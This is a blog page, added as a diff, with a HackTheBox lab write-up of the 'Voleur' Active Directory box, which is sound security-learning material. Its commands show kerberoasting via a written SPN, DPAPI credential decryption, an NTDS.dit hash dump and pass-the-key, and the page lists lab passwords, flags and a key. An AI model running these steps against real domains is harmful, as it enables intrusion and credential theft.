@@ -1,0 +1,411 @@
+<!DOCTYPE html>
+<html lang="en" dir="auto" data-theme="dark">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<meta name="robots" content="noindex, nofollow">
+<title>HTB - Voleur | hallllow</title>
+<meta name="keywords" content="active-directory, kerberoasting, writespn, dpapi, ad-recycle-bin, ntds">
+<meta name="description" content="HTB Voleur (Medium). An assumed-breach, Kerberos-only AD box: a password-protected Access_Review.xlsx on a share leaks svc_ldap and svc_iis, BloodHound shows svc_ldap has WriteSPN over svc_winrm so I kerberoast it for a WinRM shell, restore a deleted user from the AD Recycle Bin, decrypt his DPAPI credentials for jeremy.combs, SSH in as svc_backup with a leaked key, and dump NTDS.dit to pass-the-key as Administrator.">
+<meta name="author" content="hallllow">
+<link rel="canonical" href="http://localhost:1313/posts/voleur/">
+<link crossorigin="anonymous" href="/assets/css/stylesheet.c8f30aa586be0b066fdefa5936bf762cd6decb42027ffce15ff126727c5e6f33.css" integrity="sha256-yPMKpYa&#43;CwZv3vpZNr92LNbey0ICf/zhX/EmcnxebzM=" rel="preload stylesheet" as="style">
+<link rel="icon" href="http://localhost:1313/favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="http://localhost:1313/favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="http://localhost:1313/favicon-32x32.png">
+<link rel="apple-touch-icon" href="http://localhost:1313/apple-touch-icon.png">
+<link rel="mask-icon" href="http://localhost:1313/safari-pinned-tab.svg">
+<meta name="theme-color" content="#2e2e33">
+<meta name="msapplication-TileColor" content="#2e2e33">
+<link rel="alternate" hreflang="en" href="http://localhost:1313/posts/voleur/">
+<noscript>
+    <style>
+        #theme-toggle,
+        .top-link {
+            display: none;
+        }
+
+    </style>
+</noscript><link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cinzel+Decorative:wght@700;900&family=Cinzel:wght@500;600;700&family=JetBrains+Mono:wght@400;500&display=swap">
+
+</head>
+<body id="top">
+    <header class="header">
+    <nav class="header-nav">
+        <div class="logo">
+            <a href="http://localhost:1313/" accesskey="h" title="hallllow (Alt + H)">hallllow</a>
+        </div>
+        <ul id="menu" class="menu">
+            <li>
+                <a href="http://localhost:1313/whoami/" title="whoami">
+                    <span>whoami</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/posts/" title="write-ups">
+                    <span>write-ups</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/research/" title="research">
+                    <span>research</span>
+                </a>
+            </li>
+        </ul>
+    </nav>
+</header>
+<main class="main">
+
+<article class="post-single">
+  <header class="post-header">
+    <nav class="breadcrumbs" role="navigation" aria-label="Breadcrumb">
+            <a href="/">Home</a>
+            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevron-right">
+                <polyline points="9 18 15 12 9 6"></polyline>
+            </svg>
+            <a href="/posts/">write-ups</a>
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevron-right">
+        <polyline points="9 18 15 12 9 6"></polyline>
+    </svg>
+</nav>
+    <h1 class="post-title entry-hint-parent">
+      HTB - Voleur
+    </h1>
+    <div class="post-description">
+      HTB Voleur (Medium). An assumed-breach, Kerberos-only AD box: a password-protected Access_Review.xlsx on a share leaks svc_ldap and svc_iis, BloodHound shows svc_ldap has WriteSPN over svc_winrm so I kerberoast it for a WinRM shell, restore a deleted user from the AD Recycle Bin, decrypt his DPAPI credentials for jeremy.combs, SSH in as svc_backup with a leaked key, and dump NTDS.dit to pass-the-key as Administrator.
+    </div>
+    <div class="post-meta">
+
+<span title='2026-11-04 00:00:00 +0000 UTC'>November 4, 2026</span>&nbsp;·&nbsp;<span>7 min</span>&nbsp;·&nbsp;<span>hallllow</span>
+
+</div>
+  </header> 
+  <div class="post-content md-content"><p style="text-align:center">
+  <img src="featured.png" alt="Voleur box" width="250">
+</p>
+<p>
+  <img src="https://img.shields.io/badge/Platform-HackTheBox-9FEF00?style=flat&logo=hackthebox&logoColor=black" alt="Platform">
+  <img src="https://img.shields.io/badge/OS-Windows-0078D6?style=flat&logo=windows&logoColor=white" alt="OS">
+  <img src="https://img.shields.io/badge/Difficulty-Medium-orange?style=flat" alt="Difficulty">
+</p>
+<blockquote>
+<p><strong>TL;DR</strong> - An assumed-breach, Kerberos-only box starting with <code>ryan.naylor:HollowOct31Nyt</code>. A share holds a password-protected <code>Access_Review.xlsx</code>, cracked with John, which leaks cleartext creds for <code>svc_ldap</code> and <code>svc_iis</code>. BloodHound shows <code>svc_ldap</code> has <code>WriteSPN</code> over <code>svc_winrm</code>, so I add an SPN and kerberoast it, crack the hash, and get a WinRM shell (user.txt). <code>svc_ldap</code> is in <code>restore_users</code>, so I restore the deleted user <code>todd.wolfe</code> from the AD Recycle Bin, decrypt his DPAPI-protected credentials to get <code>jeremy.combs</code>, use a leaked SSH key to log in as <code>svc_backup</code>, and from there grab <code>ntds.dit</code> + <code>SYSTEM</code>, dump the hashes, and pass-the-key as <code>Administrator</code> for root.txt.</p></blockquote>
+<h2 id="recon">Recon<a hidden class="anchor" aria-hidden="true" href="#recon">#</a></h2>
+<p>As usual I kicked off with nmap. One thing to keep in mind, this is an assumed-breach box, so it hands you some initial creds up front, <code>ryan.naylor:HollowOct31Nyt</code>, and we build the whole thing from there.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sV -sC -p- 10.129.84.4 -oN nmap/voleur -Pn
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-nmapscan.png"></p>
+<p>This looks like a domain controller, we&rsquo;ve got LDAP and Kerberos open. So the first thing I did was validate the creds to see what ryan can actually touch. Small heads-up: NTLM is off on this box, so it&rsquo;s Kerberos only, which means <code>-k</code> goes on basically every command. Forget it once and you&rsquo;ll be staring at auth errors wondering what you broke. Ask me how I know.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb dc.voleur.htb -u <span style="color:#e6db74">&#39;ryan.naylor&#39;</span> -p <span style="color:#e6db74">&#39;HollowOct31Nyt&#39;</span> -k
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-nxcvoleur.png"></p>
+<p>Then I wanted to enumerate the shares this user has access to.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb dc.voleur.htb -u <span style="color:#e6db74">&#39;ryan.naylor&#39;</span> -p <span style="color:#e6db74">&#39;HollowOct31Nyt&#39;</span> -k --shares
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-shares.png"></p>
+<p>Found some interesting shares, so I used the <code>spider_plus</code> module to enumerate what&rsquo;s inside them faster and pull everything down.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb dc.voleur.htb -u <span style="color:#e6db74">&#39;ryan.naylor&#39;</span> -p <span style="color:#e6db74">&#39;HollowOct31Nyt&#39;</span> -k -M spider_plus -o DOWNLOAD_FLAG<span style="color:#f92672">=</span>True
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-spidernmap.png"></p>
+<p>I downloaded the files to my machine to go through them properly, and found an interesting one called <code>Access_Review.xlsx</code>, so I opened it.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-openbutpassword.png"></p>
+<p>But it&rsquo;s password protected, so I cracked it with John.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>office2john Access_Review.xlsx &gt; hash.txt   <span style="color:#75715e"># extract the hash</span>
+</span></span><span style="display:flex;"><span>john --wordlist<span style="color:#f92672">=</span>/usr/share/wordlists/rockyou.txt hash.txt   <span style="color:#75715e"># crack it</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-johnthecrack.png"></p>
+<p>It cracked to <code>football1</code>, so now I can read the file.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-filecontent.png"></p>
+<p>The file has some user entries and notes, and even some cleartext passwords for a couple of users in the notes, <code>svc_ldap:M1XyC9pW7qT5Vn</code> and <code>svc_iis:N5pXyW1VqM7CZ8</code>. I validated both with nxc.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap dc.voleur.htb -u svc_ldap -p M1XyC9pW7qT5Vn -k
+</span></span><span style="display:flex;"><span>nxc ldap dc.voleur.htb -u svc_iis -p N5pXyW1VqM7CZ8 -k
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-nxcbothvalid.png"></p>
+<p>Both valid, two more accounts in the pocket. Before charging in I ran BloodHound, because I&rsquo;ve got 3 users now and I&rsquo;d rather know who they actually are and what they can touch than start poking at things blindly.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodhound-python -u ryan.naylor -p HollowOct31Nyt -ns 10.129.84.4 -d voleur.htb -c all
+</span></span></code></pre></div><h2 id="bloodhound--kerberoasting-via-writespn">BloodHound → kerberoasting via WriteSPN<a hidden class="anchor" aria-hidden="true" href="#bloodhound--kerberoasting-via-writespn">#</a></h2>
+<p>I ingested the files into the BloodHound GUI and got some interesting results.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-bloodhoundgui.png"></p>
+<p><code>svc_ldap</code> has <code>WriteSPN</code> over <code>svc_winrm</code> (so I can kerberoast that service), and through the <code>restore_users</code> group it also has <code>GenericWrite</code> over <code>lacey.miller</code> and over the Second-Line Support OU (keep that <code>restore_users</code> membership in mind, it comes back later). Let&rsquo;s start with <code>lacey.miller</code>. The plan with <code>GenericWrite</code> is to add an SPN to her account and then kerberoast her, so I used bloodyAD to set the SPN.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host dc.voleur.htb -d voleur.htb -u svc_ldap -p <span style="color:#e6db74">&#39;M1XyC9pW7qT5Vn&#39;</span> -k set object lacey.miller servicePrincipalName -v <span style="color:#e6db74">&#39;HTTP/fake.voleur.htb&#39;</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-bloodyAD.png"></p>
+<p>And now I can just kerberoast her.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap dc.voleur.htb -u svc_ldap -p M1XyC9pW7qT5Vn --kerberoasting hash.txt -k
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-kerberoasting.png"></p>
+<p>Nice, let&rsquo;s save the hash and send it to John. And&hellip; yeah, that one just refused to die. Rockyou, rules, the works, nothing came out. Classic rabbit hole, and I burned a solid while on it before admitting defeat. No stress though, I still have <code>WriteSPN</code> over <code>svc_winrm</code>, so let&rsquo;s pull the exact same trick on that account instead and hope it&rsquo;s less stubborn.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host dc.voleur.htb -d voleur.htb -u svc_ldap -p <span style="color:#e6db74">&#39;M1XyC9pW7qT5Vn&#39;</span> -k set object svc_winrm servicePrincipalName -v <span style="color:#e6db74">&#39;HTTP/fake2.voleur.htb&#39;</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-spnsvcwinrm.png"></p>
+<p>Then I ran the same kerberoast command as before and got the hashes.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-kerborasting.png"></p>
+<p>Cracked it with John, this time for <code>svc_winrm</code>.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-hashcatsvcwinrm.png"></p>
+<p>And this one cracked no problem, <code>svc_winrm:AFireInsidedeOzarctica980219afi</code>. Much better. Let&rsquo;s validate it.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-nxcwinrm.png"></p>
+<p>The creds are valid, but WinRM here only accepts a Kerberos ticket, so I need to request a TGT for that user first.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getTGT.py voleur.htb/svc_winrm:<span style="color:#e6db74">&#39;AFireInsidedeOzarctica980219afi&#39;</span> -dc-ip 10.129.84.4
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-requesttgt.png"></p>
+<p>So I requested the TGT, exported it to <code>KRB5CCNAME</code>, and logged in with evil-winrm.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>export KRB5CCNAME<span style="color:#f92672">=</span>svc_winrm.ccache
+</span></span><span style="display:flex;"><span>evil-winrm -i dc.voleur.htb -r voleur.htb
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-evilwinrlog.png"></p>
+<p>And boom, we&rsquo;ve got a shell on the box. First flag in the bag:</p>
+<pre tabindex="0"><code>9de8d27b9156b07a333c896e7e4c4da9
+</code></pre><h2 id="restoring-a-deleted-user-ad-recycle-bin">Restoring a deleted user (AD Recycle Bin)<a hidden class="anchor" aria-hidden="true" href="#restoring-a-deleted-user-ad-recycle-bin">#</a></h2>
+<p>Next step, and this is where it gets fun. Back on that Excel there was a user flagged as deleted, with his password sitting right there in cleartext. And remember <code>svc_ldap</code> sits in the <code>restore_users</code> group? Yeah, time for a bit of Active Directory necromancy, we&rsquo;re bringing a dead account back to life. First I checked which user was actually deleted, I had my money on <code>todd.wolfe</code> since we&rsquo;d already seen him in the Excel.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host dc.voleur.htb -d voleur.htb -u svc_ldap -p <span style="color:#e6db74">&#39;M1XyC9pW7qT5Vn&#39;</span> -k get children --target <span style="color:#e6db74">&#39;CN=Deleted Objects,DC=voleur,DC=htb&#39;</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-deleteduser.png"></p>
+<p>Confirmed, <code>todd.wolfe</code> is the deleted user. Let&rsquo;s get him back. For this I requested a TGT for <code>svc_ldap</code> and then used bloodyAD to restore the account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getTGT.py voleur.htb/svc_ldap:<span style="color:#e6db74">&#39;M1XyC9pW7qT5Vn&#39;</span> -dc-ip 10.129.84.4
+</span></span><span style="display:flex;"><span>export KRB5CCNAME<span style="color:#f92672">=</span>svc_ldap.ccache
+</span></span><span style="display:flex;"><span>bloodyAD --host dc.voleur.htb -d voleur.htb -u svc_ldap -p <span style="color:#e6db74">&#39;M1XyC9pW7qT5Vn&#39;</span> -k set restore <span style="color:#e6db74">&#39;todd.wolfe&#39;</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-restored.png"></p>
+<p>And just like that, todd is back from the grave, <code>todd.wolfe:NightT1meP1dg3on14</code>. Let&rsquo;s make sure the resurrection actually took.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-userisbacj.png"></p>
+<p>Alive and kicking. Enumerating the shares again as todd, I found he has access to another folder inside the <code>IT</code> share, this time called <code>Second-Line Support</code>. Inside looks like an archive for users who already left the company, basically everything that was on that user&rsquo;s machine, this time for <code>todd.wolfe</code>.</p>
+<h2 id="dpapi--jeremycombs">DPAPI → jeremy.combs<a hidden class="anchor" aria-hidden="true" href="#dpapi--jeremycombs">#</a></h2>
+<p>Inside todd&rsquo;s archived profile is a copy of his old Windows data, and this is where DPAPI enters the chat. Quick rundown if you&rsquo;ve never played with it: Windows keeps protected secrets (saved credentials and that kind of thing) under the user&rsquo;s AppData, encrypted with a DPAPI master key, and that master key is itself encrypted with the user&rsquo;s password plus their SID. So if I&rsquo;ve got todd&rsquo;s password, I can peel the master key open, and then use it to crack the credential blob sitting next to it. That&rsquo;s the theory anyway, let&rsquo;s see if it holds.</p>
+<p>I found the master key, so I used dpapi.py to decrypt it with todd&rsquo;s password and SID.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dpapi.py masterkey -file 08949382-134f-4c63-b93c-ce52efc0aa88 -sid S-1-5-21-3927696377-1337352550-2781715495-1110 -password <span style="color:#e6db74">&#39;NightT1meP1dg3on14&#39;</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-dpapidicy.png"></p>
+<p>Then I used that decrypted key to decrypt the protected credential file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>dpapi.py credential -file 772275FAD58525253490A9B0039791D3 -key 0xd2832547d1d5e0a01ef271ede2d299248d1cb0320061fd5355fea2907f9cf879d10c9f329c77c4fd0b9bf83a9e240ce2b8a9dfb92a0d15969ccae6f550650a83
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-decrypted.png"></p>
+<p>And this file revealed creds for another user, <code>jeremy.combs:qT3V9pLXyN7W4m</code>. Let&rsquo;s test it.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-nxcheremy.png"></p>
+<p>Valid, so back to BloodHound I marked this user as owned to see the next step. This guy is from third-line support, so maybe he&rsquo;s got a folder on the SMB share too, and yeah he does. Inside were 2 files, an <code>id_rsa</code> (probably to SSH on port 2222) and a <code>Note.txt</code>.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-smbsharethirdline.png"></p>
+<h2 id="ssh-as-svc_backup--ntds-dump">SSH as svc_backup → NTDS dump<a hidden class="anchor" aria-hidden="true" href="#ssh-as-svc_backup--ntds-dump">#</a></h2>
+<p>The note just points us to SSH, and it mentions <code>svc_backup</code>, so let&rsquo;s log in as that user with the key on port 2222.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-loggedinssh.png"></p>
+<p>And we&rsquo;re in. Now hold on, a backup service account, on a domain controller? Oh, you already know where this is heading. That screams NTDS.dit, so let&rsquo;s go dig it out. I did a quick search for the files on the system and pulled them over to my machine.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-transfer.png"></p>
+<p>Then with secretsdump.py I dumped all the hashes.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/voleur/Images/Voleur-dumphashes.png"></p>
+<p>And there it is, every hash on the domain, Administrator included. I don&rsquo;t even need to crack anything, I&rsquo;ll just grab a TGT straight from his AES key (pass-the-key) and walk in through the front door.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getTGT.py voleur.htb/Administrator -aesKey f577668d58955ab962be9a489c032f06d84f3b66cc05de37716cac917acbeebb
+</span></span></code></pre></div><p>Export the ticket, open a session as Administrator, and the box is done.</p>
+<p><img loading="lazy" src="/posts/voleur/Images/Voleur-rootflag.png"></p>
+<p>Root flag:</p>
+<pre tabindex="0"><code>4adaf757d6eff2fca6620789ba6320dc
+</code></pre><h2 id="kill-chain-summary">Kill chain summary<a hidden class="anchor" aria-hidden="true" href="#kill-chain-summary">#</a></h2>
+<table>
+  <thead>
+      <tr>
+          <th>Phase</th>
+          <th>Vector</th>
+          <th>Result</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>Recon</td>
+          <td>assumed breach <code>ryan.naylor</code>, SMB spider</td>
+          <td><code>Access_Review.xlsx</code> (cracked: <code>football1</code>)</td>
+      </tr>
+      <tr>
+          <td>Foothold</td>
+          <td>cleartext creds in the xlsx notes</td>
+          <td><code>svc_ldap</code> + <code>svc_iis</code></td>
+      </tr>
+      <tr>
+          <td>User</td>
+          <td><code>WriteSPN</code> over <code>svc_winrm</code> → kerberoast + TGT</td>
+          <td>WinRM shell (user.txt)</td>
+      </tr>
+      <tr>
+          <td>Lateral</td>
+          <td><code>restore_users</code> → restore <code>todd.wolfe</code> from Recycle Bin</td>
+          <td>todd&rsquo;s archived profile</td>
+      </tr>
+      <tr>
+          <td>Lateral</td>
+          <td>DPAPI master key + credential decrypt</td>
+          <td><code>jeremy.combs</code> → SSH key → <code>svc_backup</code></td>
+      </tr>
+      <tr>
+          <td>Root</td>
+          <td>grab <code>ntds.dit</code> + <code>SYSTEM</code>, secretsdump, pass-the-key</td>
+          <td><code>Administrator</code> (root.txt)</td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="final-thoughts">Final thoughts<a hidden class="anchor" aria-hidden="true" href="#final-thoughts">#</a></h2>
+<p>Long one, but a really clean chain once the pieces click. What I liked most is how everything loops back on itself, that <code>restore_users</code> group gave me the ACLs to kerberoast AND the power to raise todd from the dead, and todd&rsquo;s DPAPI loot then handed me the next user. No single crazy exploit, just one solid pivot feeding into the next. The Kerberos-only setup kept me honest too, no lazy NTLM shortcuts, you actually have to babysit your tickets the whole way through. Really enjoyed this one.</p>
+
+
+  </div>
+
+  <footer class="post-footer">
+    <ul class="post-tags">
+      <li><a href="http://localhost:1313/tags/active-directory/">Active-Directory</a></li>
+      <li><a href="http://localhost:1313/tags/kerberoasting/">Kerberoasting</a></li>
+      <li><a href="http://localhost:1313/tags/writespn/">Writespn</a></li>
+      <li><a href="http://localhost:1313/tags/dpapi/">Dpapi</a></li>
+      <li><a href="http://localhost:1313/tags/ad-recycle-bin/">Ad-Recycle-Bin</a></li>
+      <li><a href="http://localhost:1313/tags/ntds/">Ntds</a></li>
+    </ul>
+<nav class="paginav">
+  <a class="prev" href="http://localhost:1313/posts/craft/">
+    <span class="title">« Prev</span>
+    <span>HTB - Craft</span>
+  </a>
+  <a class="next" href="http://localhost:1313/posts/ghost/">
+    <span class="title">Next »</span>
+    <span>HTB - Ghost</span>
+  </a>
+</nav>
+
+  </footer>
+</article>
+    </main>
+    
+<footer class="footer">
+        <span>&copy; 2026 <a href="http://localhost:1313/">hallllow</a></span> · 
+
+    
+    
+    <span>
+        Powered by
+        <a href="https://gohugo.io/?utm_source=papermod" rel="noopener" target="_blank">Hugo</a> &
+        <a href="https://github.com/adityatelange/hugo-PaperMod/" rel="noopener" target="_blank">PaperMod</a>
+    </span>
+</footer>
+<a href="#top" id="top-link" class="top-link hidden" aria-label="go to top" title="Go to Top (Alt + G)" accesskey="g">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevrons-up">
+        <polyline points="17 11 12 6 7 11"></polyline>
+        <polyline points="17 18 12 13 7 18"></polyline>
+    </svg>
+</a><div class="hw-wall" aria-hidden="true"></div>
+<div class="hw-veil" aria-hidden="true"></div>
+<canvas id="hw-snow" aria-hidden="true"></canvas>
+<script>
+(function(){
+  try{
+    document.body.classList.add('hw-on');
+    
+  }catch(e){}
+
+   
+  var els=[].slice.call(document.querySelectorAll('.hw-reveal'));
+  if(els.length){
+    if('IntersectionObserver' in window){
+      var io=new IntersectionObserver(function(en){en.forEach(function(e){if(e.isIntersecting){e.target.classList.add('in');io.unobserve(e.target);}});},{threshold:0.1});
+      els.forEach(function(e,i){e.style.transitionDelay=(i%4)*70+'ms';io.observe(e);});
+    } else { els.forEach(function(e){e.classList.add('in');}); }
+  }
+
+   
+  var c=document.getElementById('hw-snow'); if(!c) return;
+  var ctx=c.getContext('2d'), reduce=window.matchMedia&&window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var W=0,H=0,DPR=Math.min(window.devicePixelRatio||1,2),fl=[];
+  function resize(){W=window.innerWidth;H=window.innerHeight;c.width=W*DPR;c.height=H*DPR;ctx.setTransform(DPR,0,0,DPR,0,0);
+    var n=reduce?0:Math.round(Math.min(170,W/10)); fl=[];
+    for(var i=0;i<n;i++)fl.push({x:Math.random()*W,y:Math.random()*H,r:Math.random()*2.3+0.5,s:Math.random()*0.6+0.22,d:Math.random()*6.28,sw:Math.random()*0.8+0.2,a:Math.random()*0.45+0.3});}
+  var t0=performance.now();
+  function draw(now){var t=now-t0;ctx.clearRect(0,0,W,H);
+    for(var i=0;i<fl.length;i++){var f=fl[i];f.y+=f.s*0.9;f.x+=Math.sin(t*0.0006+f.d)*f.sw*0.4;if(f.y>H+5){f.y=-5;f.x=Math.random()*W;}if(f.x>W+5)f.x=-5;if(f.x<-5)f.x=W+5;
+      ctx.beginPath();ctx.arc(f.x,f.y,f.r,0,6.283);ctx.fillStyle='rgba(233,240,246,'+f.a+')';ctx.fill();}
+    requestAnimationFrame(draw);}
+  window.addEventListener('resize',resize);resize();
+  if(!reduce)requestAnimationFrame(draw);
+})();
+</script>
+
+
+<script>
+    let menu = document.getElementById('menu');
+    if (menu) {
+        
+        const scrollPosition = localStorage.getItem("menu-scroll-position");
+        if (scrollPosition) {
+            menu.scrollLeft = parseInt(scrollPosition, 10);
+        }
+        
+        menu.onscroll = function () {
+            localStorage.setItem("menu-scroll-position", menu.scrollLeft);
+        }
+    }
+
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener("click", function (e) {
+            e.preventDefault();
+            var id = this.getAttribute("href").substr(1);
+            if (!window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView({
+                    behavior: "smooth"
+                });
+            } else {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView();
+            }
+            if (id === "top") {
+                history.replaceState(null, null, " ");
+            } else {
+                history.pushState(null, null, `#${id}`);
+            }
+        });
+    });
+
+</script>
+<script>
+    var toplink = document.getElementById("top-link");
+    window.onscroll = function () {
+        const scrollThreshold = window.innerHeight;
+        if (document.body.scrollTop > scrollThreshold || document.documentElement.scrollTop > scrollThreshold) {
+            toplink.classList.remove("hidden");
+        } else {
+            toplink.classList.add("hidden");
+        }
+    };
+
+</script>
+<script>
+    document.querySelectorAll('pre > code').forEach((codeblock) => {
+        const container = codeblock.parentNode.parentNode;
+
+        const copybutton = document.createElement('button');
+        copybutton.classList.add('copy-code');
+        copybutton.innerHTML = 'copy';
+
+        function copyingDone() {
+            copybutton.innerHTML = 'copied!';
+            setTimeout(() => {
+                copybutton.innerHTML = 'copy';
+            }, 2000);
+        }
+
+        copybutton.addEventListener('click', (cb) => {
+            if ('clipboard' in navigator) {
+                navigator.clipboard.writeText(codeblock.textContent);
+                copyingDone();
+                return;
+            }
+
+            const range = document.createRange();
+            range.selectNodeContents(codeblock);
+            const selection = window.getSelection();
+            selection.removeAllRanges();
+            selection.addRange(range);
+            try {
+                document.execCommand('copy');
+                copyingDone();
+            } catch (e) { };
+            selection.removeRange(range);
+        });
+
+        if (container.classList.contains("highlight")) {
+            container.appendChild(copybutton);
+        } else if (container.parentNode.firstChild == container) {
+            
+        } else if (codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.nodeName == "TABLE") {
+            
+            codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.appendChild(copybutton);
+        } else {
+            
+            codeblock.parentNode.appendChild(copybutton);
+        }
+    });
+</script>
+</body>
+
+</html>
